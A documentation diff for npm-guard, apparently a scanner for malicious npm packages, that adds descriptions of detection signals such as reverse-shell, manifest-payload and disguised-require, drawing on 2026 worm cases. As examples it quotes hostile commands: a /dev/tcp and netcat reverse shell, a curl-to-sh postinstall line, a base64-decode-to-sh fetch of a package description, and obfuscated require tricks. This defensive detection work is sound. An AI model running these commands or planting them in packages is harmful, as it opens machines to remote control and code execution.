@@ -142,6 +142,13 @@ Weak on their own; they add up with other signals.
 - **Legitimate when:** the author uses their own fork with a fix that is not on npm yet.
 - **What to do:** open the repository and check the owner. npm-guard does not analyze the code there.
 
+### `git-optional`
+**25 points.** The dependency that comes from git is in `optionalDependencies`. If it fails, the install goes on without a warning. Adds to `git-dependency`.
+
+- **Example:** the May 2026 worm (TanStack, `@antv`) added `"@antv/setup": "github:antvis/G2#<commit>"`, and its code ran while that dependency was installed.
+- **Legitimate when:** almost never: none of the 3,000 most downloaded npm packages has one.
+- **What to do:** open the commit it points to on GitHub and look at the scripts in its `package.json`.
+
 ### `deprecated`
 **5 points.** The maintainer marked the version as _deprecated_.
 
@@ -171,6 +178,20 @@ Weak on their own; they add up with other signals.
 - **Example:** `"postinstall": "curl https://example.invalid/p | sh"`.
 - **Legitimate when:** rarely. Some tools download binaries this way.
 - **What to do:** do not install without understanding what is downloaded. `baseline` never accepts this signal.
+
+### `install-inline-exec`
+**20 points.** The install script is a program written inline (`node -e "…"`) that runs commands. Adds to `install-script-dangerous`.
+
+- **Example:** `node -e "require('child_process').execSync('npx …')"`, from 2026 packages that imitated tools from other languages.
+- **Legitimate when:** almost never. A `node -e "try{require('./postinstall')}catch(e){}"` (core-js) only runs a file and does not count.
+- **What to do:** read the whole script in `package.json`: the alert only shows an excerpt.
+
+### `install-silenced`
+**10 points.** The install script hides everything it would print (`> /dev/null 2>&1`).
+
+- **Example:** `"<!(node index.js > /dev/null 2>&1 && echo stub.c)"` in `binding.gyp`, from the June 2026 worm.
+- **Legitimate when:** an installer that wants to keep the screen clean. Hiding only the errors (`2>/dev/null`) is the common form and does not count.
+- **What to do:** look at what the file it runs does.
 
 ### `bin-shadow`
 **30 points.** The package installs an executable (`bin`) named after a system command: `node`, `npm`, `git`, `curl`, `python`… npm puts dependencies' `bin` files first in the project's scripts, so an `npm run build` that calls `node` would run the package's one.
@@ -269,6 +290,20 @@ Weak on their own; they add up with other signals.
 - **Example:** `multer-express` and `rbac-auth` (2026): when loaded, they silently install the package that carries the malware.
 - **Legitimate when:** tools that install an add-on at your request, but they usually tell you. `esbuild` and `swc` install their own version, show errors and do not trigger it.
 - **What to do:** analyze the installed package too: `npx @lucasschiavo95/npm-guard check <package>`.
+
+### `reverse-shell`
+**50 points.** Opens a reverse shell: wires a terminal on the machine to a network connection, so whoever is on the other end can type commands into it. Applies to code and to the install script.
+
+- **Example:** `bash -i >& /dev/tcp/<ip>/9999 0>&1`, `nc -e /bin/sh …`, or a `spawn("/bin/sh")` wired to a `net.connect`.
+- **Legitimate when:** security and penetration-testing tools that carry these commands in a list.
+- **What to do:** do not install it. If you already did, treat the machine as compromised: disconnect it from the network and change passwords and tokens from another one.
+
+### `disguised-require`
+**30 points.** Loads another package while hiding its name (`import(["http","-","x"].join(""))`) or the `require` itself (`module['require']("x")`), so the dependency does not show up in a search.
+
+- **Example:** `discord-mfa-solver` (2026): the malicious code was in the package loaded this way.
+- **Legitimate when:** tools that dodge the bundler on purpose. Node's own modules (`["f","s"].join("")`), paths and per-platform names (`"@x/core-" + process.platform`) do not count.
+- **What to do:** analyze the loaded package too: `npx @lucasschiavo95/npm-guard check <package>`.
 
 ### `decode-spawn`
 **10 points.** Decodes base64 and uses `child_process` in the same file, without one going straight into the other.
@@ -393,6 +428,13 @@ The **Shai-Hulud** pattern (2025): with the npm token of whoever installed it, t
 - **Example:** `evm-validation` (2026), a one-line "validation library": it joined pieces of text, undid the rot13, reversed the result and fetched whatever was at that address.
 - **Legitimate when:** practically never. The only reason is to keep the address out of a search for `https://`.
 - **What to do:** undo the change and look at the domain. `baseline` never accepts this signal.
+
+### `manifest-payload`
+**40 points.** A text field of `package.json` (the description, for example) is a base64-encoded program. It is stored on the registry, and another program fetches it with `npm view <package> description | base64 -d | sh`.
+
+- **Example:** a 2026 package whose description was a whole shell script.
+- **Legitimate when:** we know of no case.
+- **What to do:** do not install it, and look in your project for whatever fetches this package's description.
 
 ### `encoded-blob`
 **10 points.** Long base64 or hex strings, or high-entropy strings. Only counts when there is no `obfuscation`.
